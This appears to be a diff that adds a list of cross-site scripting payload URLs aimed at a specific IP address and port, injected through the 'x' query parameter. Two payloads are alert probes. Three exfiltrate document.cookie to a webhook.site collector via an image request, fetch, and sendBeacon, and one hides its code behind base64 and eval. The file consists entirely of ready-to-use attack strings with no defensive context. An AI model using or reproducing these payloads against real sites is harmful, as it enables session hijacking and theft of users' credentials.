@@ -1,0 +1,6 @@
+basic_alert: http://202.10.42.145:9020/?x=alert%281%29
+domain_alert: http://202.10.42.145:9020/?x=alert%28document.domain%29
+exfil_cookie_img: http://202.10.42.145:9020/?x=%28new%20Image%28%29%29.src%3D%27https%3A%2F%2Fwebhook.site%2F12345678-abcd-efgh-ijkl-1234567890ab%3Fc%3D%27%2Bdocument.cookie
+exfil_cookie_fetch: http://202.10.42.145:9020/?x=fetch%28%27https%3A%2F%2Fwebhook.site%2F12345678-abcd-efgh-ijkl-1234567890ab%3Fc%3D%27%2Bdocument.cookie%29.catch%28%28%29%3D%3E%7B%7D%29
+exfil_cookie_beacon: http://202.10.42.145:9020/?x=navigator.sendBeacon%28%27https%3A%2F%2Fwebhook.site%2F12345678-abcd-efgh-ijkl-1234567890ab%3Fc%3D%27%2Bdocument.cookie%29
+atob_eval: http://202.10.42.145:9020/?x=eval%28atob%28%27YWxlcnQoZG9jdW1lbnQuZG9tYWluKQ%3D%3D%27%29%29
